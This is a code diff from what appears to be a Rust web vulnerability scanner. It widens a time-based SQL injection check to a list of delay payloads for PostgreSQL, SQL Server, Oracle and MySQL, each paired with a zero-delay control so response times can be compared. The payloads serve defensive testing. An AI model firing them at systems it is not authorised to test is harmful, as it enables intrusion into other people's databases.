@@ -841,14 +841,25 @@ async fn sqli_time(sh: &Shared, req: &Req, point: &Point) {
         ),
     ];
     if sh.strength() != Strength::Low {
-        variants.push((
-            format!("{orig}';SELECT pg_sleep({n})--"),
-            format!("{orig}';SELECT pg_sleep(0)--"),
-        ));
-        variants.push((
-            format!("{orig}';WAITFOR DELAY '0:0:{n}'--"),
-            format!("{orig}';WAITFOR DELAY '0:0:0'--"),
-        ));
+        // Each is what comes after the value, with `{n}` standing for the seconds. A second statement needs a
+        // driver that runs one; the `AND` forms do not.
+        for after in [
+            // PostgreSQL
+            "';SELECT pg_sleep({n})--",
+            "' AND 1=(SELECT 1 FROM PG_SLEEP({n}))-- -",
+            " AND 1=(SELECT 1 FROM PG_SLEEP({n}))-- -",
+            // SQL Server
+            "';WAITFOR DELAY '0:0:{n}'--",
+            ";WAITFOR DELAY '0:0:{n}'--",
+            // Oracle
+            "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',{n})-- -",
+            " AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',{n})-- -",
+            // MySQL, in double quotes
+            "\" AND SLEEP({n})-- -",
+        ] {
+            let with = |secs: u64| format!("{orig}{}", after.replace("{n}", &secs.to_string()));
+            variants.push((with(n), with(0)));
+        }
     }
     for (slow, fast) in variants {
         let Some(r) = timed(sh, req, point, &slow, &fast).await else {
